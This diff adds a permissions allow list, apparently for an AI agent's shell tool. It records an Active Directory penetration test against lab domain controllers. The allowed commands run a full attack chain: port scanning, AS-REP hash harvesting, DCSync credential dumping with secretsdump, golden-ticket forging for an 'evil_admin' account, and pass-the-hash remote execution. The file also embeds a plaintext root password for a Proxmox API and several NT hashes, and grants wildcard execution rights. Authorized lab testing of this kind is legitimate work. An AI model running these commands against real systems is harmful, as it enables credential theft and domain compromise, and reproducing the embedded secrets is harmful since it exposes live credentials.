@@ -1,0 +1,40 @@
+{
+  "permissions": {
+    "allow": [
+      "Bash(chmod +x /home/yacine/pentest/DC01/run_pentest.sh)",
+      "Bash(curl -s -k -X POST https://192.168.1.210:8006/api2/json/access/ticket -d 'username=root@pam&password=Avehri@tili1990')",
+      "Bash(python3 -c ' *)",
+      "Bash(mkdir -p /home/yacine/pentest/DC01/recon)",
+      "Bash(nmap -sS -sV -p 53,88,135,139,389,445,464,593,636,3268,3269,3389,5985,5986,9389 --open -T4 -oN /home/yacine/pentest/DC01/recon/nmap_ports.txt 192.168.1.10)",
+      "Bash(dpkg -l)",
+      "Bash(awk '{print $2, $3}' pip3 list)",
+      "Read(//usr/bin/**)",
+      "Read(//usr/sbin/**)",
+      "Read(//usr/**)",
+      "Bash(dpkg -l samba-common-bin ldap-utils)",
+      "Bash(pip3 install *)",
+      "Bash(python3 -m pip install --user impacket ldap3)",
+      "Bash(curl -s https://bootstrap.pypa.io/get-pip.py -o /tmp/get-pip.py)",
+      "Bash(python3 /tmp/get-pip.py --user)",
+      "Bash(python3 /tmp/get-pip.py --user --break-system-packages)",
+      "Bash(~/.local/bin/pip install *)",
+      "Bash(python3)",
+      "Bash(python3 -m impacket.examples.GetNPUsers -dc-ip 192.168.1.10 -request -format hashcat -outputfile /home/yacine/pentest/DC01/exploitation/asrep_hashes.txt sevenkingdoms.local/)",
+      "Bash(mkdir -p /home/yacine/pentest/DC01/exploitation)",
+      "Bash('~/.local/bin/GetNPUsers.py' -dc-ip 192.168.1.10 -request -format hashcat -outputfile /home/yacine/pentest/DC01/exploitation/asrep_hashes.txt sevenkingdoms.local/)",
+      "Bash(mkdir -p /home/yacine/pentest/DC01/loot)",
+      "Bash('~/.local/bin/secretsdump.py' -dc-ip 192.168.1.10 -just-dc sevenkingdoms.local/vagrant:vagrant@192.168.1.10)",
+      "Bash(tee /home/yacine/pentest/DC01/loot/secretsdump_output.txt)",
+      "Bash(mkdir -p /home/yacine/pentest/DC01/post-exploitation)",
+      "Bash('~/.local/bin/ticketer.py' -nthash 7260925064f84c43114bb14f23949c3b -domain-sid S-1-5-21-2577802445-1722334094-2599422429 -domain sevenkingdoms.local evil_admin)",
+      "Bash(mv evil_admin.ccache /home/yacine/pentest/DC01/post-exploitation/golden_ticket.ccache)",
+      "Bash('~/.local/bin/wmiexec.py' -nooutput -hashes aad3b435b51404eeaad3b435b51404ee:c66d72021a2d4744409969a581a1705e Administrator@192.168.1.10 'cmd /c del C:\\\\loot.txt')",
+      "Bash('~/.local/bin/secretsdump.py' -dc-ip 192.168.1.10 sevenkingdoms.local/vagrant:vagrant@192.168.1.10)",
+      "Bash(tee /home/yacine/pentest/DC01/loot/secretsdump_all.txt)",
+      "Bash('~/.local/bin/secretsdump.py' -dc-ip 192.168.1.11 -just-dc-ntlm north.sevenkingdoms.local/vagrant:vagrant@192.168.1.11)",
+      "Bash(tee /home/yacine/pentest/DC02/loot/secretsdump.txt)",
+      "Bash('~/.local/bin/secretsdump.py' -dc-ip 192.168.1.12 -just-dc-ntlm essos.local/vagrant:vagrant@192.168.1.12)",
+      "Bash(tee /home/yacine/pentest/DC03/loot/secretsdump.txt)"
+    ]
+  }
+}
